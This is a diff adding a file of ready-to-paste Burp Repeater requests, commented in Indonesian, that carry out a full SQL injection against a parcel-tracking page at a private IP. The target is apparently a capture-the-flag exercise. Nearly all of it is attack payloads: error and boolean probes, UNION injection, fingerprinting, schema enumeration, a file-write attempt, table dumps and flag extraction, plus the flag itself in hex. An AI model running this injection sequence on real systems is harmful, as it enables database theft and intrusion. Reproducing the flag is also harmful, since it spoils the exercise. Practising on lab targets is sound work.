@@ -1,0 +1,158 @@
+# ============================================================================
+# PAI Parcel — request mentah siap tempel ke Burp Repeater
+# Target : http://10.183.15.120:8103
+# Cara   : Proxy -> HTTP history -> klik kanan -> Send to Repeater -> Ctrl+R
+#          Lalu ganti baris `no=` sesuai langkah dan tekan Send (Ctrl+Space).
+# Catatan: karakter khusus di URL (%27 ' , %23 # , %20 spasi) boleh diketik
+#          mentah lalu sorot + Ctrl+U di Repeater, atau pakai yang sudah
+#          di-encode di bawah ini.
+# ============================================================================
+
+# ---------------------------------------------------------------------------
+# LANGKAH 0 — baseline (mengembalikan "In transit")
+# ---------------------------------------------------------------------------
+GET /index.php?no=1001 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 1 — error-based confirmation
+# Respons: "Tracking service fault ... near ''' at line 1"
+# ---------------------------------------------------------------------------
+GET /index.php?no=1001%27 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 2 — boolean TRUE / FALSE
+# TRUE  -> panel Tracking result ("In transit")
+# FALSE -> "No parcel found for ..."
+# ---------------------------------------------------------------------------
+GET /index.php?no=1001+and+1%3D1 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+GET /index.php?no=1001+and+1%3D2 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 3 — hitung kolom
+# order by 1 -> valid ; order by 2 -> Unknown column '2' in 'order clause'
+# ---------------------------------------------------------------------------
+GET /index.php?no=1+order+by+1 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+GET /index.php?no=1+order+by+2 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 4 — UNION satu kolom (status menampilkan "1")
+# ---------------------------------------------------------------------------
+GET /index.php?no=-1+union+select+1 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 5 — fingerprint
+# ---------------------------------------------------------------------------
+GET /index.php?no=-1+union+select+concat(%27ver%3D%27%2C%40%40version%2C%27+db%3D%27%2Cdatabase()%2C%27+user%3D%27%2Ccurrent_user()) HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 6 — daftar tabel -> audit_log,parcels
+# ---------------------------------------------------------------------------
+GET /index.php?no=-1+union+select+group_concat(table_name)+from+information_schema.tables+where+table_schema%3Ddatabase() HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 7 — daftar kolom
+# ---------------------------------------------------------------------------
+GET /index.php?no=-1+union+select+group_concat(table_name%2C%27.%27%2Ccolumn_name)+from+information_schema.columns+where+table_schema%3Ddatabase() HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 8 — cek hak akses (file read/write tertutup)
+# ---------------------------------------------------------------------------
+GET /index.php?no=-1+union+select+group_concat(privilege_type)+from+information_schema.user_privileges HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+GET /index.php?no=-1+union+select+%27x%27+into+outfile+%27%2Ftmp%2Fx%27 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 9 — dump tabel (pakai separator terlihat supaya tidak terpotong)
+# ---------------------------------------------------------------------------
+GET /index.php?no=-1+union+select+group_concat(tracking_no%2C%27+%3D%3E+%27%2Cstatus+separator+%27+%3B%3B+%27)+from+parcels HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+GET /index.php?no=-1+union+select+group_concat(id%2C%27+%3A%3A+%27%2Cevent+separator+%27+%23%23%23+%27)+from+audit_log HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 10 — FLAG
+# ---------------------------------------------------------------------------
+GET /index.php?no=-1+union+select+event+from+audit_log+where+id%3D2 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
+
+
+# ---------------------------------------------------------------------------
+# LANGKAH 11 — verifikasi byte-per-byte (hindari salah baca karakter)
+# 5041497B33727230725F62347333645F6C33346B7D
+#  l kecil = 0x6C , angka nol = 0x30
+# ---------------------------------------------------------------------------
+GET /index.php?no=-1+union+select+hex(event)+from+audit_log+where+id%3D2 HTTP/1.1
+Host: 10.183.15.120:8103
+User-Agent: Mozilla/5.0
+Accept: text/html
+Connection: close
